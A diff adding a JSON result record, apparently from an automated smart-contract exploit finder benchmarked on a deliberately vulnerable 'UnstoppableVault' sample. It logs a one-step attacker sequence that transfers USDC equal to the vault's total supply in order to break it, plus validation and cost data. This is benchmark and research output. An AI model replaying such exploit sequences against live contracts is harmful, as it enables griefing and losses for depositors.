@@ -1,0 +1,72 @@
+{
+  "schema_version": 1,
+  "protocol_id": "rq3-heldout-v1",
+  "sample_id": "unstoppable/Vuln_UnstoppableVault.vy",
+  "dataset_version": "961130b4b17c",
+  "engine_version": "22ce12ecf497db269cf6da9acbcb0ec26217f6d7",
+  "mode": "D",
+  "seed": 4,
+  "budget_sequences": 3000,
+  "is_mock": false,
+  "status": "found",
+  "findings": [],
+  "evidence": {
+    "oracle": "O3",
+    "profit_usd": -1000000.0,
+    "victim_loss_usd": -1000000.0,
+    "oracle_reproduced": true,
+    "ground_truth_validated": true,
+    "replay_validation_status": "ground_truth_validated",
+    "target_functions": [],
+    "actions": [
+      {
+        "k": "call",
+        "by": "attacker",
+        "fn": {
+          "$fn": {
+            "contract": "USDC",
+            "signature": "transfer(address,uint256)"
+          }
+        },
+        "args": [
+          {
+            "$tuple": [
+              "a",
+              "target"
+            ]
+          },
+          {
+            "$view": [
+              "target",
+              {
+                "$bytes": "18160ddd"
+              },
+              null
+            ]
+          }
+        ],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      }
+    ],
+    "trace": [
+      "attacker: USDC.transfer(target, view:18160ddd())"
+    ],
+    "poc_path": "rq3/results_v1_sync/poc/unstoppable__Vuln_UnstoppableVault__D_seed4.json"
+  },
+  "cost": {
+    "setup_seconds": 0.752,
+    "static_seconds": 0.0,
+    "dynamic_seconds": 0.226,
+    "total_seconds": 0.9785,
+    "sequences_executed": 3,
+    "transactions_executed": 13
+  },
+  "error": null
+}
